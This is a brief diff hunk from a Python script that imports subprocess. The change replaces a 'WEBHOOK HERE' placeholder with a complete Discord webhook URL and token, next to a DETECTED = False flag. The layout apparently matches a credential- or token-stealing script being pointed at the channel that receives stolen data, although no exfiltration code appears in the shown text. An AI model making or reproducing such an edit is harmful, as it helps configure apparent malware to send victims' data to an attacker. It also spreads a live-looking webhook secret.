@@ -20,7 +20,7 @@ import subprocess
 #
 
 
-hook = "WEBHOOK HERE"
+hook = "https://discord.com/api/webhooks/1587422502118887454/pYx5zfSlQ0H8fnIwHiuvSbB1uC2sd8jPZqjuKfJuLrcuywBA5B990UDosuApMQJQxqUf"
 DETECTED = False
 
 
